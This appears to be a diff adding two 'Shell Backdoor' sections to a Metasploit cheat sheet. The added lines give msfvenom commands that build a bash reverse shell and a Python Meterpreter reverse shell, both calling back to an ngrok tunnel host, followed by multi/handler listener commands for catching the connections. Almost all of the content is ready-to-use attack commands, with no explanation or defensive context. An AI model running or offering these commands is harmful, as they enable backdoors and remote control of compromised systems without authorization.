@@ -78,6 +78,32 @@ Use Web Shell
 * exploit
 ```
 ***
+### [>] Shell Backdoor Metasploit For Bash
+```
+create Web Shell
+* msfvenom -p  cmd/unix/reverse_bash LHOST=0.tcp.ngrok.io LPORT=[PORT] -f raw > shell.sh
+
+Use Web Shell
+* use exploit/multi/handler
+* set payload cmd/unix/reverse_bash
+* set lhost 127.0.0.1
+* set lport 22
+* exploit
+```
+### [>] Shell Backdoor Metasploit For Python
+```
+create Web Shell
+* msfvenom -p python/meterpreter/reverse_tcp lhost=0.tcp.ngrok.io lport=15527 -f raw -o Webshell.py
+
+Use Web Shell
+* use exploit/multi/handler
+* set payload python/meterpreter/reverse_tcp
+* set lhost 127.0.0.1
+* set lport 22
+* exploit
+```
+***
+
 ## [x] Generate Shell Metasploit
 ```
 Metasploit Listeners
